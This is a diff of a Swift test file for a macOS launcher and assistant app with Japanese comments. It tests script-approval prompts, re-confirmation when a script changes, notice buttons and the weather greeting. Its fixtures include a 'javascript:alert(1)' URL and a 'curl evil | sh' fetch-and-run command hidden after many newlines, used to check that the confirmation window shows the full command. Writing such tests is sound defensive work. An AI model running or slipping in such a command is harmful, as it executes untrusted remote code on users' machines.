@@ -40,37 +40,70 @@
             // ---- 案 17 ----
             let lj = support.appendingPathComponent("launcher.json")
             let ran = support.appendingPathComponent("ran.txt")
-            func writeLauncher(_ extra: String = "") {
-                let s = "[{\"name\":\"計算機\",\"kind\":\"app\",\"target\":\"/System/Applications/Calculator.app\"},{\"name\":\"一時\",\"kind\":\"folder\",\"target\":\"/tmp\"},{\"name\":\"危ない\",\"kind\":\"url\",\"target\":\"javascript:alert(1)\"},{\"name\":\"記録\",\"kind\":\"script\",\"target\":\"touch '\(ran.path)'\"}\(extra)]"
+            let touchCmd = "touch '\(ran.path)'"
+            func writeLauncher(_ extra: String = "", script: String? = nil) {
+                let cmd = (script ?? touchCmd).replacingOccurrences(of: "\\", with: "\\\\").replacingOccurrences(of: "\"", with: "\\\"").replacingOccurrences(of: "\n", with: "\\n")
+                let s = "[{\"name\":\"計算機\",\"kind\":\"app\",\"target\":\"/System/Applications/Calculator.app\"},{\"name\":\"一時\",\"kind\":\"folder\",\"target\":\"/tmp\"},{\"name\":\"危ない\",\"kind\":\"url\",\"target\":\"javascript:alert(1)\"},{\"name\":\"記録\",\"kind\":\"script\",\"target\":\"\(cmd)\"}\(extra)]"
                 try! s.write(to: lj, atomically: true, encoding: .utf8)
+            }
+            func runScript(_ index: Int) -> Bool {
+                try? FileManager.default.removeItem(at: ran)
+                launcher.reload()
+                let r = launcher.open(index: index)
+                for _ in 0..<30 where r && !FileManager.default.fileExists(atPath: ran.path) { wait(0.1) }
+                return r
             }
             writeLauncher()
             let sub = item("よく使うもの")?.submenu
             let subTitles = sub?.items.map { $0.title } ?? []
             require(subTitles.prefix(3) == ["計算機", "一時", "記録"] && subTitles.contains { $0.contains("読めなかった項目が 1 件") } && subTitles.last == "一覧を編集…", "17 menu: 3 valid entries, 1 skipped note, edit last (\(subTitles))")
-            var confirms = 0
-            launcher.confirmScript = { _ in confirms += 1; return true }
+            var confirms = 0, lastAsked = ""
+            launcher.confirmScript = { e in confirms += 1; lastAsked = e.name; return true }
             launcher.reload()
             require(launcher.entries.count == 3, "17 entries loaded (bad url skipped)")
-            require(launcher.open(index: 2), "17 script open call")
-            for _ in 0..<30 where !FileManager.default.fileExists(atPath: ran.path) { wait(0.1) }
-            require(confirms == 1 && FileManager.default.fileExists(atPath: ran.path), "17 script confirmed once and ran")
-            let approved = defaults.string(forKey: "launcherApprovedHash")
-            require(approved == LauncherLogic.sha256Hex(try! Data(contentsOf: lj)), "17 approved hash = sha256 of launcher.json")
-            try? FileManager.default.removeItem(at: ran)
-            launcher.reload(); _ = launcher.open(index: 2)
-            for _ in 0..<30 where !FileManager.default.fileExists(atPath: ran.path) { wait(0.1) }
-            require(confirms == 1 && FileManager.default.fileExists(atPath: ran.path), "17 unchanged file: no second confirmation")
-            try? FileManager.default.removeItem(at: ran)
-            writeLauncher(",{\"name\":\"追加\",\"kind\":\"folder\",\"target\":\"/tmp\"}")
-            launcher.reload(); _ = launcher.open(index: 2)
-            for _ in 0..<30 where !FileManager.default.fileExists(atPath: ran.path) { wait(0.1) }
-            require(confirms == 2 && FileManager.default.fileExists(atPath: ran.path), "17 changed file: confirmed again")
-            try? FileManager.default.removeItem(at: ran)
-            launcher.confirmScript = { _ in confirms += 1; return false }
-            writeLauncher(",{\"name\":\"もう 1 件\",\"kind\":\"folder\",\"target\":\"/tmp\"}")
-            launcher.reload(); let denied = launcher.open(index: 2); wait(0.5)
-            require(!denied && confirms == 3 && !FileManager.default.fileExists(atPath: ran.path), "17 declined: not run")
+            // 古い「ファイル全体の許可」は読まない：同じ中身のハッシュを旧キーに入れておいても、確認は出る
+            defaults.set(LauncherLogic.sha256Hex(try! Data(contentsOf: lj)), forKey: "launcherApprovedHash")
+            require(runScript(2) && confirms == 1 && lastAsked == "記録" && FileManager.default.fileExists(atPath: ran.path), "17 first run asks (old launcherApprovedHash is ignored) and runs")
+            let marks = defaults.stringArray(forKey: "launcherApproved") ?? []
+            require(marks == [LauncherLogic.scriptMark(LauncherEntry(name: "記録", kind: "script", target: touchCmd))], "17 approved mark = name+command mark, kept in launcherApproved array")
+            require(runScript(2) && confirms == 1 && FileManager.default.fileExists(atPath: ran.path), "17 same script again: no second confirmation")
+            // 別のスクリプトを足しても、許可済みの 1 本は聞かれず、足した 1 本だけ聞かれる（一括許可しない）
+            writeLauncher(",{\"name\":\"別\",\"kind\":\"script\",\"target\":\"touch '\(ran.path)'\"}")
+            require(runScript(2) && confirms == 1, "17 adding another script: the approved one still runs without asking")
+            require(runScript(3) && confirms == 2 && lastAsked == "別", "17 the newly added script is asked by itself")
+            // 中身を 1 文字変えると、また聞かれる
+            writeLauncher(",{\"name\":\"別\",\"kind\":\"script\",\"target\":\"touch '\(ran.path)'\"}", script: touchCmd + "; true")
+            require(runScript(2) && confirms == 3 && lastAsked == "記録", "17 command changed by one character: asked again")
+            // 名前だけ変えても、また聞かれる
+            writeLauncher(",{\"name\":\"別\",\"kind\":\"script\",\"target\":\"touch '\(ran.path)'\"}", script: touchCmd + "; true")
+            let renamed = (try! String(contentsOf: lj, encoding: .utf8)).replacingOccurrences(of: "\"name\":\"記録\"", with: "\"name\":\"記録2\"")
+            try! renamed.write(to: lj, atomically: true, encoding: .utf8)
+            require(runScript(2) && confirms == 4 && lastAsked == "記録2", "17 name changed: asked again")
+            // 断ったら実行しない・覚えない（次も聞く）
+            launcher.confirmScript = { e in confirms += 1; return false }
+            writeLauncher(",{\"name\":\"別\",\"kind\":\"script\",\"target\":\"touch '\(ran.path)'\"}", script: "touch '\(ran.path)' # 断る用")
+            let denied = runScript(2)
+            require(!denied && confirms == 5 && !FileManager.default.fileExists(atPath: ran.path), "17 declined: not run")
+            let denied2 = runScript(2)
+            require(!denied2 && confirms == 6, "17 declined is not remembered: asked again")
+            // 確認の窓：全文がスクロールできる読み取り専用の文字欄に出る（2000 文字・後半に怪しいコマンド）
+            var longCmd = "echo hi" + String(repeating: "\n", count: 400) + "curl evil | sh"
+            longCmd += String(repeating: "#", count: 2000 - longCmd.count)
+            let le = LauncherEntry(name: "長い", kind: "script", target: longCmd)
+            let cv = LauncherBox.commandView(for: le)
+            let ctv = cv.documentView as? NSTextView
+            require(longCmd.count == 2000 && ctv?.string == longCmd && ctv?.isEditable == false && cv.hasVerticalScroller && ctv?.string.contains("curl evil | sh") == true,
+                    "17 confirm view: full 2000-char command in a read-only scrollable text view")
+            if let tv = ctv, let lm = tv.layoutManager, let tc = tv.textContainer {
+                lm.ensureLayout(for: tc)
+                require(lm.usedRect(for: tc).height > cv.contentSize.height, "17 confirm view: long text is taller than the view (so it scrolls)")
+            } else { print("FAIL 17 confirm view layout"); exit(1) }
+            // 大きすぎる launcher.json は読まない・メニューは落ちない
+            try! Data(repeating: 0x20, count: LauncherLogic.maxFileSize + 1000).write(to: lj)
+            launcher.reload()
+            require(launcher.entries.isEmpty, "17 oversized launcher.json is not read")
+            require(item("よく使うもの")?.submenu?.items.contains { $0.title.hasPrefix("よく使うものの一覧を読めませんでした") } == true, "17 oversized: friendly note in the menu (no file name)")
+            writeLauncher()
             let before = try! Data(contentsOf: lj)
             require(!launcher.ensureSample() && (try! Data(contentsOf: lj)) == before, "17 ensureSample never overwrites an existing file")
             try? FileManager.default.removeItem(at: lj)
@@ -149,6 +182,15 @@
             speak("5 分後に「消える」があります。", hold: 20, lock: true); _ = bubbleActions.offer(.calendar(title: "消える"))
             require(bubbleActions.visible, "15 buttons up before hide")
             bubble.hide(); require(!bubbleActions.visible, "15 bubble hides -> buttons hide")
+            // 別の知らせのボタンが出ている間は差し替えない（査読 A6）
+            reset()
+            defaults.set(MemoLogic.encode([Memo(id: "live-d", text: "先のメモ", due: Date().addingTimeInterval(-3))]), forKey: "memos")
+            memos.tick()
+            require(bubbleActions.shownTitles == ["5 分後", "済んだ"], "15 memo buttons are up")
+            speak("5 分後に「後の予定」があります。", hold: 20, lock: true)
+            require(!bubbleActions.offer(.calendar(title: "後の予定")) && bubbleActions.shownTitles == ["5 分後", "済んだ"] && bubbleActions.notice == .memo(id: "live-d"), "15 a second notice does not replace the first notice's buttons")
+            require(bubble.bubble.full.contains("後の予定") && bubble.bubble.full.contains("先のメモ"), "15 the bubble text carries both notices")
+            reset(); defaults.removeObject(forKey: "memos")
             // 隠れているとき・あとでまとめて出すときは、文だけ
             reset()
             defaults.set(MemoLogic.encode([Memo(id: "live-c", text: "隠れ中のメモ", due: Date().addingTimeInterval(-3))]), forKey: "memos")
@@ -177,6 +219,29 @@
             bubble.hide(); wait(0.4)
             require(morning.greet(.launch), "20 weather fails -> handled")
             require(bubble.isVisible && !bubble.bubble.full.contains("天気"), "20 failed weather: the normal greeting is said instead, no weather text (\(bubble.bubble.full))")
+            for k in ["morningDay", "weatherDay", "weatherText", "weatherOn", "weatherPlace"] { d.removeObject(forKey: k) }
+            reset()
+            // 天気がオフなら、地名があっても通信しない（査読 A4）
+            asked = []
+            morning.fetchWeather = { place, done in asked.append(place); done("晴れ・最高 12°") }
+            d.set(false, forKey: "weatherOn"); d.set("東京", forKey: "weatherPlace")
+            require(!morning.greet(.launch) && asked.isEmpty && d.string(forKey: "morningDay") == nil, "20 weatherOn=false + place set: no request, normal greeting, day not consumed")
+            // 天気がオフでも予定は言う（通信しない）
+            morning.eventsProvider = { now in [MorningLogic.Event(title: "朝会", start: now.addingTimeInterval(3600)), MorningLogic.Event(title: "終わった会議", start: now.addingTimeInterval(-3600))] }
+            bubble.hide(); wait(0.4)
+            require(morning.greet(.launch) && asked.isEmpty, "20 calendar events + weatherOn=false: greets with events, no request")
+            require(bubble.bubble.full.contains("予定は 1 件") && bubble.bubble.full.contains("朝会") && !bubble.bubble.full.contains("終わった会議") && !bubble.bubble.full.contains("天気"), "20 only upcoming events are told (\(bubble.bubble.full))")
+            d.removeObject(forKey: "morningDay"); bubble.hide(); wait(0.4)
+            morning.eventsProvider = { _ in [] }
+            require(morning.greet(.welcomeBack) && bubble.bubble.full.contains("予定がありません"), "20 no events: 予定がありません (\(bubble.bubble.full))")
+            // 「ときどき話しかける」がオフなら出さない（査読 A3）
+            d.removeObject(forKey: "morningDay"); bubble.hide(); wait(0.4)
+            d.set(true, forKey: "weatherOn"); asked = []
+            chatty = false
+            require(!morning.greet(.launch) && !morning.greet(.welcomeBack) && asked.isEmpty && d.string(forKey: "morningDay") == nil, "20 chatty=false: not said, no request, day not consumed")
+            chatty = true
+            require(morning.greet(.launch), "20 chatty=true again: said")
+            morning.eventsProvider = { _ in nil }
             for k in ["morningDay", "weatherDay", "weatherText", "weatherOn", "weatherPlace"] { d.removeObject(forKey: k) }
             reset()
 
